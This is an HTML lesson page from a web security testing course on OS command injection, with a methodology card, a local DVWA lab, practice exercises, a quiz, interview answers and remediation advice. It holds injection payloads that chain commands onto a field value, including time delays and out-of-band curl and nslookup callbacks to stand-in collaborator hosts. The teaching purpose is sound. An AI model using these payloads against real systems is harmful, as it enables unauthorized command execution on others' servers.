@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.5 · WSTG-INPV-12 · Command injection</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.5</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.5 · WSTG-INPV-12</p>
+<h1>Command injection</h1>
+<p class="subtitle">Your input lands in a shell command, and a separator buys you a second command.</p>
+<div class="meta">
+  <span><b>Time</b> ~45 min</span>
+  <span><b>You'll be able to</b> inject OS command separators, choose the right ones per platform, and prove execution by output, timing, or an out-of-band callback</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/06-Command_Injection/">WSTG-INPV-12 (latest 11.6)</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> command injection is as bad as it gets — it's code execution on the server, so it's almost always critical, and it hides in the dull features: a "ping this host" tool, a PDF generator, an image thumbnailer, a DNS lookup. Finding one changes the whole report's conclusion.
+  <strong>Interviews:</strong> "How do you test for command injection when nothing shows in the response?" is the discriminator question. The answer — timing and out-of-band — is what proves you can find <em>blind</em> bugs, not just the obvious ones.
+  <strong>OSCP / engagements:</strong> this is the straightest web-to-shell path there is. A separator and <code>whoami</code> turn a form field into a foothold on the box.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (1.7, 7.2 &amp; 7.4)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 1.7 you fingerprinted the OS. Why does Windows vs Linux change your command-injection separators and payloads?</li>
+    <li>From 7.2's ladder, what do you do when a bug shows no output at all?</li>
+    <li>In 7.4 the datastore changed but the bug class didn't. What's the "interpreter" here?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. Linux uses <code>;</code>, <code>&amp;&amp;</code>, <code>|</code>; Windows uses <code>&amp;</code> and <code>&amp;&amp;</code>; commands differ (<code>whoami</code> works on both, but <code>id</code>/<code>dir</code>/<code>type</code> don't). 2. Go blind — infer with timing or an out-of-band callback instead of visible output. 3. The operating-system shell — your input is parsed by <code>/bin/sh</code> or <code>cmd.exe</code>.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: a separator turns one command into two</h2>
+<p>OS command injection happens when an application builds a shell command out of user input and hands it to the operating system. The developer intended your input to be an <em>argument</em> — a hostname to ping, a filename to convert — but because the whole thing is passed to a shell, a <strong>command separator</strong> (<code>;</code>, <code>&amp;</code>, <code>&amp;&amp;</code>, <code>|</code>, a newline, or a substitution like <code>$(…)</code> or back-ticks) lets you end the intended command and start your own. The shell happily runs both. The platform matters: the shell (<code>/bin/sh</code> vs <code>cmd.exe</code>) decides which separators work and which commands exist, so your OS fingerprint from 1.7 is load-bearing here. And because so many of these features show you nothing useful in the response, the real skill is <strong>blind</strong> confirmation — making the server wait (timing) or reach out to a host you control (out-of-band) so you can prove execution even when you can't see the output.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it on any feature that might shell out.</p>
+<div class="method">
+  <div class="mhead">Test for OS command injection — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify inputs that reach an operating-system shell command, and determine whether a command separator lets you execute arbitrary commands on the server — visibly, by timing, or via an out-of-band channel.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Features that smell of shelling out: network tools (ping, traceroute, nslookup, whois), file converters and image/PDF processors, backup and archive functions, log viewers, and anything that names an external binary. Confirm the OS first (from 1.7): the platform decides separators (<code>;</code>, <code>&amp;&amp;</code>, <code>|</code> on Linux; <code>&amp;</code>, <code>&amp;&amp;</code> on Windows) and which probe command exists.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Append a separator and a harmless command to a value that already works: <code>127.0.0.1; whoami</code> (or <code>& whoami</code> on Windows). If the response shows the command's output alongside the normal result, you have visible injection. Also try substitution forms — <code>$(whoami)</code> and <code>`whoami`</code> — which fire even inside quotes.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Go blind. <em>Time-based:</em> inject a delay — <code>; sleep 10</code> on Linux, <code>& ping -n 10 127.0.0.1</code> / <code>& timeout 10</code> on Windows — and measure the response time. <em>Out-of-band:</em> make the server resolve or request a unique host you control (<code>; nslookup x.collab</code>, <code>; curl http://x.collab</code>) and watch for the DNS/HTTP hit. Try each separator and both quoting contexts; a payload that needs to break out of quotes uses <code>"</code> or <code>'</code> first.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Capture command output in the response, a reliable, repeatable delay matching your sleep value, or an out-of-band interaction logged on your collaborator from a unique subdomain only your payload could have produced. Any one of the three, tied to your request and payload, proves remote command execution.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A WAF delay or network jitter faking a time-based hit (repeat and compare against a no-sleep baseline); input passed to a safe API that uses an argument array rather than a shell (no separator works); error pages that echo your payload without running it; and an OOB callback caused by the scanner itself, not the target. Always vary the delay length to prove causation.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've tried every separator and substitution form in the correct OS syntax, across quoted and unquoted contexts, and confirmed with timing <em>and</em> out-of-band probes — and nothing executes. That pattern is consistent with the app using a safe exec API (argument arrays, no shell). Only then record the input as not injectable.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Arbitrary command execution on the server: full read/write of files, credential and secret theft, lateral movement, and a foothold for complete host and often network compromise. It is the highest-impact web vulnerability class, routinely rated critical.</div></div>
+</div>
+
+<h2><span class="num">03</span>Separators, platforms, and the blind channels</h2>
+<p>You rarely need anything exotic — you need the right separator for the platform and a way to see the result. Keep this beside you.</p>
+<table>
+  <thead><tr><th>Technique</th><th>Linux</th><th>Windows</th></tr></thead>
+  <tbody>
+    <tr><td><b>Chain, run both</b></td><td><code>a; whoami</code> &nbsp; <code>a && whoami</code></td><td><code>a & whoami</code> &nbsp; <code>a && whoami</code></td></tr>
+    <tr><td><b>Pipe output in</b></td><td><code>a | whoami</code></td><td><code>a | whoami</code></td></tr>
+    <tr><td><b>Substitution (fires in quotes)</b></td><td><code>$(whoami)</code> &nbsp; <code>`whoami`</code></td><td><em>(cmd: limited)</em></td></tr>
+    <tr><td><b>Time-based blind</b></td><td><code>; sleep 10</code></td><td><code>& ping -n 11 127.0.0.1</code> &nbsp; <code>& timeout 10</code></td></tr>
+    <tr><td><b>Out-of-band</b></td><td><code>; nslookup x.collab</code> &nbsp; <code>; curl http://x.collab</code></td><td><code>& nslookup x.collab</code></td></tr>
+  </tbody>
+</table>
+<p class="muted"><code>whoami</code> is the universal first probe — it exists on both platforms and its output is unmistakable. If your input is placed inside quotes in the command, break out first (<code>"</code> or <code>'</code>) or use <code>$(…)</code>/back-ticks, which execute without needing to close a quote.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="An application concatenates user input into a ping command; a semicolon separator ends the ping and runs a second attacker command in the same shell">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">One shell string, two commands</text>
+
+  <rect x="30" y="40" width="580" height="58" rx="8" fill="none" stroke="var(--rule)"/>
+  <text x="44" y="59" font-weight="700" fill="var(--muted)" font-size="11">WHAT THE APP BUILDS</text>
+  <text x="44" y="82" font-family="var(--mono)" font-size="12" fill="var(--ink)">sh -c "ping -c1 </text>
+  <text x="195" y="82" font-family="var(--mono)" font-size="12" fill="var(--accent)">[input]</text>
+  <text x="250" y="82" font-family="var(--mono)" font-size="12" fill="var(--ink)">"</text>
+  <text x="44" y="94" fill="var(--muted)" font-size="10.5">input is meant to be a hostname and nothing else</text>
+
+  <text x="320" y="120" text-anchor="middle" fill="var(--muted)" font-size="16">↓ input = <tspan font-family="var(--mono)" fill="var(--accent)" font-size="13">127.0.0.1; whoami</tspan></text>
+
+  <rect x="30" y="132" width="580" height="58" rx="8" fill="var(--accent)" opacity="0.08" stroke="var(--accent)"/>
+  <text x="44" y="151" font-weight="700" fill="var(--accent)" font-size="11">WHAT THE SHELL RUNS</text>
+  <text x="44" y="174" font-family="var(--mono)" font-size="12" fill="var(--ink)">ping -c1 127.0.0.1</text>
+  <text x="210" y="174" font-family="var(--mono)" font-size="12" fill="var(--accent)" font-weight="700">; whoami</text>
+  <text x="44" y="186" fill="var(--muted)" font-size="10.5">the ; ends the ping; the shell then runs whoami as a second command</text>
+
+  <text x="320" y="214" text-anchor="middle" fill="var(--muted)" font-size="16">↓ no output shown? go blind</text>
+
+  <rect x="30" y="226" width="275" height="56" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+  <text x="167" y="246" text-anchor="middle" font-weight="700">Time-based</text>
+  <text x="167" y="264" text-anchor="middle" fill="var(--muted)" font-size="10.5">; sleep 10 → response hangs 10s</text>
+  <text x="167" y="278" text-anchor="middle" fill="var(--muted)" font-size="10.5">vary the delay to prove causation</text>
+
+  <rect x="335" y="226" width="275" height="56" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+  <text x="472" y="246" text-anchor="middle" font-weight="700">Out-of-band</text>
+  <text x="472" y="264" text-anchor="middle" fill="var(--muted)" font-size="10.5">; curl http://x.collab</text>
+  <text x="472" y="278" text-anchor="middle" fill="var(--muted)" font-size="10.5">unique subdomain hits your server</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — command injection in DVWA</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop has no classic shell-out, so use <strong>DVWA</strong> locally. In <code>wsl</code>: <code>docker run --rm -it -p 8080:80 vulnerables/web-dvwa</code>, browse <code>http://localhost:8080</code>, log in <code>admin / password</code>, create/reset the DB, set <em>DVWA Security</em> to <em>Low</em>, then open <em>Command Injection</em>. The field submits an IP to a <code>ping</code> command — a real shell sink. Enter payloads in the field, or replay via <code>curl.exe</code> with your session cookie.</p></div>
+
+<ol class="steps">
+  <li><b>Baseline the feature</b>
+<pre><code><span class="c"># in the DVWA Command Injection box, submit a normal value first</span>
+127.0.0.1</code></pre>
+<p class="explain">Always establish what "normal" looks like. DVWA runs <code>ping</code> against your input and shows the output. Knowing the baseline response and timing is what lets you spot a change when you inject — and later prove a blind delay against a no-payload reference.</p></li>
+
+  <li><b>Inject a separator + probe command (beat 3)</b>
+<pre><code><span class="c"># ; ends the ping; whoami runs as a second command in the same shell</span>
+127.0.0.1; whoami</code></pre>
+<p class="explain">If the page now prints a username (like <code>www-data</code>) under the ping output, you have visible command injection — code execution on the server. <code>whoami</code> is the ideal first probe: it exists on Linux and Windows and its output can't be mistaken for anything else.</p></li>
+
+  <li><b>Try the platform's other separators</b>
+<pre><code><span class="c"># different shells/filters accept different separators — test them all</span>
+127.0.0.1 | whoami</code></pre>
+<p class="explain">If <code>;</code> is filtered, <code>|</code> pipes the ping output into your command, and <code>&amp;</code>/<code>&amp;&amp;</code> chain it; on Windows <code>&amp;</code> is the reliable one. Substitution forms <code>$(whoami)</code> and <code>`whoami`</code> fire even when your input is wrapped in quotes. Cycling separators is how you beat naive blocklist filters.</p></li>
+
+  <li><b>Go blind with a timing probe (beat 4)</b>
+<pre><code><span class="c"># when output is suppressed, make the server WAIT and measure the response</span>
+127.0.0.1; sleep 10</code></pre>
+<p class="explain">If a feature shells out but hides the result, a 10-second hang that doesn't happen without the payload proves execution. Vary the number — <code>sleep 5</code> vs <code>sleep 10</code> — and confirm the response time tracks it, which rules out random network jitter faking the delay.</p></li>
+
+  <li><b>Confirm out-of-band (beat 5)</b>
+<pre><code><span class="c"># make the server reach a unique host you control; a DNS/HTTP hit = execution</span>
+127.0.0.1; nslookup cmdi-$RANDOM.oob.yourcollab.net</code></pre>
+<p class="explain">Even when timing is unreliable or egress is one-way, an out-of-band callback is undeniable: the server resolves or fetches a unique subdomain only your payload could have generated, and you see it land in Burp Collaborator (or your own DNS/HTTP listener). Unique markers per request let you attribute the hit to the exact payload.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">Here every separator fired on DVWA Low — a critical RCE finding, documented with the request, the payload, and the <code>whoami</code> output or the collaborator hit. On a real target, if no separator, substitution, timing or OOB probe executed across both quoting contexts, that's consistent with a safe exec API passing arguments as an array — then you record "no command injection", backed by what you tried.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the injection payloads</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="127.0.0.1; whoami">
+    <p class="task-text"><b>1.</b> Write a visible-output command-injection payload for a "ping a host" field.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"127\\.0\\.0\\.1|localhost|[0-9]", "ok":"Keeps a working base value", "miss":"Start with a value the command already accepts"},
+        {"re":";|&&?|\\||`|\\$\\(", "ok":"Adds a command separator", "miss":"Add a separator like ; & | or $( )"},
+        {"re":"whoami|id|hostname|dir|type", "ok":"Runs a proof command", "miss":"Append a command whose output is unmistakable, e.g. whoami"} ]
+    </script>
+    <p class="model-note"><code>whoami</code> works on Linux and Windows — the ideal first probe.</p>
+  </div>
+  <div class="task" data-model="127.0.0.1 & ping -n 11 127.0.0.1">
+    <p class="task-text"><b>2.</b> Write a <em>time-based blind</em> payload for when no output is shown (Windows-friendly).</p>
+    <script type="application/json" class="checks">
+      [ {"re":";|&&?|\\|", "ok":"Adds a separator", "miss":"Add a command separator"},
+        {"re":"sleep|ping|timeout", "ok":"Uses a delay command", "miss":"Use sleep / ping / timeout to force a measurable delay"},
+        {"re":"-n|-c|[0-9]{1,2}", "ok":"Specifies a count/duration", "miss":"Give it a count or duration you can measure"} ]
+    </script>
+    <p class="model-note">Linux: <code>; sleep 10</code>. Windows has no <code>sleep</code>, so <code>ping -n</code> or <code>timeout</code> gives the delay.</p>
+  </div>
+  <div class="task" data-model="127.0.0.1; curl http://cmdi.oob.example">
+    <p class="task-text"><b>3.</b> Write an <em>out-of-band</em> payload that makes the server call a host you control.</p>
+    <script type="application/json" class="checks">
+      [ {"re":";|&&?|\\||`|\\$\\(", "ok":"Adds a separator", "miss":"Add a command separator"},
+        {"re":"curl|wget|nslookup|dig|ping", "ok":"Triggers a network callback", "miss":"Use curl / wget / nslookup to reach your host"},
+        {"re":"[a-z0-9-]+\\.[a-z]+", "ok":"Targets a domain you monitor", "miss":"Point it at a unique host you can watch"} ]
+    </script>
+    <p class="model-note">A unique subdomain per request lets you attribute the DNS/HTTP hit to the exact payload that fired.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. What makes command injection possible?</p>
+    <ol class="q-options">
+      <li>The server runs an outdated kernel</li>
+      <li>The response is not compressed</li>
+      <li>User input is placed into a shell command string, so a separator can add a second command</li>
+      <li>The site uses cookies for sessions</li>
+    </ol>
+    <div class="q-explain">When input is concatenated into a command handed to a shell, a separator (<code>;</code>, <code>&amp;</code>, <code>|</code>, <code>$()</code>) lets you terminate the intended command and run your own.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. Why is <code>whoami</code> the go-to first probe?</p>
+    <ol class="q-options">
+      <li>It exists on Linux and Windows and its output is unmistakable</li>
+      <li>It is the only command that bypasses firewalls</li>
+      <li>It automatically escalates to root</li>
+      <li>It works even if there's no command injection</li>
+    </ol>
+    <div class="q-explain">A cross-platform command with a clear, recognisable output is ideal for confirming execution without guessing the OS first.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. The feature clearly shells out but shows no command output. What's your move?</p>
+    <ol class="q-options">
+      <li>Conclude there is no vulnerability</li>
+      <li>Only try the <code>;</code> separator and stop</li>
+      <li>Report it as a low-severity information leak</li>
+      <li>Go blind — time-based delay and an out-of-band callback</li>
+    </ol>
+    <div class="q-explain">No visible output means you infer execution: a measurable delay from <code>sleep</code>/<code>ping</code>, or a DNS/HTTP hit on a host you control.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. A <code>; sleep 10</code> payload gives one slow response. Is that proof?</p>
+    <ol class="q-options">
+      <li>Yes — one slow response always confirms it</li>
+      <li>Not yet — vary the delay (5 vs 10) and compare to a no-payload baseline to rule out jitter</li>
+      <li>No — timing can never prove command injection</li>
+      <li>Only if the response is exactly 10.000 seconds</li>
+    </ol>
+    <div class="q-explain">Network noise can fake a single delay. Causation is proven when the response time tracks the delay you set, compared against a baseline.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">5. Your input is wrapped in double quotes inside the command. Which payload still executes?</p>
+    <ol class="q-options">
+      <li>A plain <code>; whoami</code> with no quote handling</li>
+      <li>Nothing — quoted input can never be injected</li>
+      <li>Break out with <code>"</code> first, or use <code>$(whoami)</code> / back-ticks which run inside quotes</li>
+      <li>Only a URL-encoded newline</li>
+    </ol>
+    <div class="q-explain">Inside quotes a bare separator may be literal text; you either close the quote first or use command substitution, which the shell evaluates even within double quotes.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 1.7)</span> Why does the OS fingerprint matter before you inject commands?</p>
+    <ol class="q-options">
+      <li>Separators and available commands differ between Linux and Windows shells</li>
+      <li>Only Linux servers can run web apps</li>
+      <li>The OS sets the HTTP version used</li>
+      <li>Windows disables command injection entirely</li>
+    </ol>
+    <div class="q-explain"><code>;</code> and <code>sleep</code> are Linux; <code>&amp;</code>, <code>ping -n</code> and <code>timeout</code> suit Windows. Knowing the OS from 1.7 stops you wasting payloads that can't run.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 7.2)</span> How does the command-injection ladder echo the SQLi ladder?</p>
+    <ol class="q-options">
+      <li>Both end at a login bypass</li>
+      <li>Both only work over HTTPS</li>
+      <li>Neither can be confirmed without a scanner</li>
+      <li>Both climb visible → blind-timing → out-of-band when earlier rungs give no signal</li>
+    </ol>
+    <div class="q-explain">The structure is the same: start with visible output, drop to timing when nothing shows, then out-of-band when timing is unreliable. Only the interpreter differs.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is OS command injection and why is it so severe?</p>
+  <p class="ivsay">"It's when an app builds a shell command from user input, so a separator — <code>;</code>, <code>&amp;</code>, <code>|</code>, <code>$()</code> — lets me end the intended command and run my own on the server. It's severe because it's direct code execution: I can read files, steal secrets, and use it as a foothold to take the host and pivot. It's almost always rated critical."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test a 'ping a host' feature for command injection?</p>
+  <p class="ivsay">"I baseline a normal value, then append a separator and <code>whoami</code> and look for the output. I cycle separators — <code>;</code>, <code>&amp;&amp;</code>, <code>|</code>, and <code>$()</code>/back-ticks for quoted contexts — using the right syntax for the OS I fingerprinted. If nothing shows, I go blind: <code>sleep</code> or <code>ping -n</code> for timing, varying the delay to prove causation, and an out-of-band callback to a unique host I control. Any of visible output, a tracking delay, or a collaborator hit confirms RCE."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You get one slow response to a sleep payload. Real finding or noise?</p>
+  <p class="ivsay">"I don't trust a single delay — jitter or a WAF can fake it. I prove causation: send <code>sleep 5</code> and <code>sleep 10</code> and show the response time tracks the value, against a no-payload baseline. If I can, I corroborate with an out-of-band probe — a DNS hit from a unique subdomain is unambiguous. Only a consistent, controllable signal goes in the report as confirmed."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How is command injection fixed properly?</p>
+  <p class="ivsay">"Don't call a shell at all — use a language API that executes the binary directly with an <em>argument array</em>, so input is a parameter and never parsed as shell syntax. If a feature only needs, say, a hostname, validate it against a strict allowlist of expected characters. Run the service as a low-privilege user and sandbox it so a residual bug is contained. Escaping shell metacharacters is fragile and easy to get wrong; avoiding the shell removes the problem."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A PDF export feature seems to invoke an external tool but returns only the PDF. How do you test it?</p>
+  <p class="ivsay">"That's a classic blind shell-out. I inject into every field that could reach the converter's command line — filename, title, URL — with substitution payloads like <code>$(sleep 10)</code> and back-ticks, since these often sit inside quoted arguments. I confirm with timing I can vary and an out-of-band callback from the server. If it executes, I've got RCE through a feature nobody suspected, and I report it with the delay/collaborator evidence rather than any visible output."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Spin up DVWA, run steps 2–5, and paste the <code>whoami</code> output plus your timing result. We'll talk through why this is critical, how you'd safely demonstrate impact on a client engagement without touching anything destructive, and how to write RCE up in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/06-Command_Injection/">WSTG-INPV-12 — Testing for Command Injection</a> (latest numbering 11.6). ~10 minutes. Note the examples that place input inside existing quotes — they're why substitution (<code>$()</code>, back-ticks) matters alongside plain separators. <span class="muted">(The "latest" guide numbers Command Injection as section 06.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/os-command-injection/lab-simple">OS command injection, simple case</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/os-command-injection/lab-blind-time-delays">Blind OS command injection with time delays</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/oscommandinjection">Command Injection</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0004-nosql-orm-injection.html">← 7.4 · NoSQL and ORM injection</a>
+  <a href="0006-code-injection-file-inclusion.html">Next: 7.6 · Code injection and file inclusion →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
